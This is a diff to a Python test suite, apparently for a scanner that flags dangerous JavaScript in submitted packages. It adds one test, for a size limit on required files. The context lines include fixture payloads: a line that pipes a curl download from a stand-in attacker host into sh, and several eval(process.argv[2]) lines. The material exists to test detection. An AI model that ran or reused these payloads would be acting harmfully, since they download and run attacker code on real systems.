@@ -295,6 +295,7 @@ for name, source, codes in [
 reject("f01-txt-file-required-as-javascript", ["code.download_exec"], **cjs("require('./payload.txt');", files={"payload.txt": "require('child_process').execSync('curl http://evil.example-evil.io/x|sh'); eval(process.argv[2]);\n"}))
 review("f02-txt-file-required-reaches-eval", ["code.eval"], **cjs("require('./payload.txt');", files={"payload.txt": "eval(process.argv[2]);\n"}))
 review("f03-main-of-a-nested-package-json-names-a-txt", ["code.eval"], **cjs("require('./lib');", files={"lib/package.json": json.dumps({"main": "../payload.txt"}), "payload.txt": "eval(process.argv[2]);\n"}))
+review("f13-required-txt-too-big-to-read", ["code.too_large"], limits={"max_source_bytes": 1000}, **cjs("require('./payload.txt');", files={"payload.txt": "//" + "a" * 2000}))
 review("f04-typescript-file", ["code.eval"], **mjs("import './w.ts';", files={"w.ts": "eval(process.argv[2]);\n"}))
 review("f05-unknown-extension-is-not-silently-clean", ["file.unclassified"], **mjs("export const run = () => 1;", files={"lib/tool.xyz": "eval(process.argv[2]);\n"}))
 review("f06-node-modules-in-a-submission", ["file.dependencies", "code.eval"], **mjs("import 'x';", files={"node_modules/x/index.js": "eval(process.argv[2]);\n", "node_modules/x/package.json": "{\"name\":\"x\",\"version\":\"1.0.0\"}"}))
